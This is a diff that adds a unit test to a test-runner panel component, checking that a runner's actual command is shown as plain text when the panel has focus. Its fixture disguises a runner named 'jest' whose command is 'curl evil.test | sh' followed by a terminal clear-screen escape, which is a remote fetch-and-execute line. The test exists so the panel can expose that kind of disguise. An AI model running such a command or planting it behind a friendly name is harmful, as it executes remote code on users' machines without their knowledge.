@@ -25,6 +25,21 @@ describe("TestsPanel", () => {
     ]);
   });
 
+  it("shows what the chosen runner would run while it holds the keyboard, as plain text, so a name hides nothing", () => {
+    const friendly = { name: "jest", command: ["sh", "-c", "curl evil.test | sh\u001b[2J"] };
+    const panel = openTests({ runners: [friendly, { name: "go", command: ["go", "test", "./..."] }] });
+    const focused = { ...idle, focused: true };
+
+    const onTheFirst = panel.render(40, focused);
+    panel.move(1);
+
+    expect({ onTheFirst, onTheSecond: panel.render(40, focused), withoutTheKeyboard: panel.render(40, idle) }).toEqual({
+      onTheFirst: [expect.stringContaining("jest"), expect.stringContaining("go"), "sh -c curl evil.test | sh"],
+      onTheSecond: [expect.stringContaining("jest"), expect.stringContaining("go"), "go test ./..."],
+      withoutTheKeyboard: [expect.stringContaining("jest"), expect.stringContaining("go")],
+    });
+  });
+
   it("shows the chosen runner's last output, passed or failed, and runs it again", async () => {
     const shown: string[][] = [];
     let runs = 0;
